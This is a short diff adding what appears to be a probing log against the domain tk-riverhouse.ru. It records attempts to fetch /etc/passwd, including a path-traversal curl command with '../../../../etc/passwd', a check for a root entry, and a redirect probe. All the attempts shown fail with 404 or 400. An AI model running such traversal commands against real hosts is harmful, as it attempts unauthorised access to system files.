@@ -1,0 +1,33 @@
+# date: 2026-12-24T22:40:27+03:00
+# retry /etc/passwd once (previous timeout)
+GET /etc/passwd -> rc=0 status=404 size=3976 type=text/html; charset=utf-8
+root_match=0
+
+# command: curl -sS --path-as-is --max-time 15 -D - 'https://tk-riverhouse.ru/../../../../etc/passwd' (400 body kept, max 500 bytes)
+HTTP/2 400 
+server: nginx/1.30.9
+date: Thu, 24 Dec 2026 19:40:37 GMT
+content-type: text/html
+content-length: 157
+
+# body_bytes: 157
+<html>
+<head><title>400 Bad Request</title></head>
+<body>
+<center><h1>400 Bad Request</h1></center>
+<hr><center>nginx/1.30.9</center>
+</body>
+</html>
+
+root_match=0
+
+# retry plain HTTP directory redirect target once: curl -sS --max-time 12 -D - -o /dev/null 'http://tk-riverhouse.ru/api/'
+HTTP/1.1 301 Moved Permanently
+Server: nginx/1.30.9
+Date: Thu, 24 Dec 2026 19:40:38 GMT
+Content-Type: text/html
+Content-Length: 169
+Connection: keep-alive
+Location: https://tk-riverhouse.ru:443/api/
+
+# curl_exit: 0
